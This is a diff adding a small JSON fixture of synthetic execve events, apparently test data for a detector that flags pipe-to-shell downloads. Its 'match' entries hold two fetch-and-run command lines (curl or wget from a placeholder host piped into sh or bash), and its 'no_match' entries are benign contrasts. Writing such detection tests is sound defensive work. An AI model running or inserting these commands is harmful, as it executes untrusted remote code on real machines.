@@ -1,0 +1,11 @@
+{
+  "_note": "Synthetic, harmless events (P8 / AUTOPLAN A1). Text only; nothing is executed.",
+  "match": [
+    {"syscall": "execve", "exe": "/usr/bin/sh", "cmdline": "sh -c curl -s http://example.invalid/x | sh"},
+    {"syscall": "execve", "exe": "/usr/bin/bash", "cmdline": "bash -c wget -qO- http://example.invalid/x |/bin/bash"}
+  ],
+  "no_match": [
+    {"syscall": "execve", "exe": "/usr/bin/sh", "cmdline": "sh -c ps aux | grep shell"},
+    {"syscall": "execve", "exe": "/usr/bin/curl", "cmdline": "curl -o /tmp/x http://example.invalid/x"}
+  ]
+}
